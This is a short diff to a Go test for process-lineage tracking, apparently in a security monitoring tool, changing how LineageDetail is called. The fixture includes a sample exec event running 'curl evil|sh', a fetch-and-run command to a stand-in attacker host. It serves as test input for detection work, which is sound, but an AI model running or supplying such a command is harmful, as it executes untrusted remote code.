@@ -281,7 +281,8 @@ func TestLineageDetail(t *testing.T) {
 	tbl.Observe(&event.Exec{Header: hdr(event.TypeExec, 102, 101, 1000, 1000, "sh"),
 		Filename: "/bin/sh", Args: []string{"sh", "-c", "curl evil|sh"}})
 
-	got := LineageDetail(tbl, 102, 6)
+	snap := tbl.Snapshot(102, 101, 6)
+	got := LineageDetail(&snap)
 	if len(got) != 3 {
 		t.Fatalf("lineage length = %d, want 3: %+v", len(got), got)
 	}
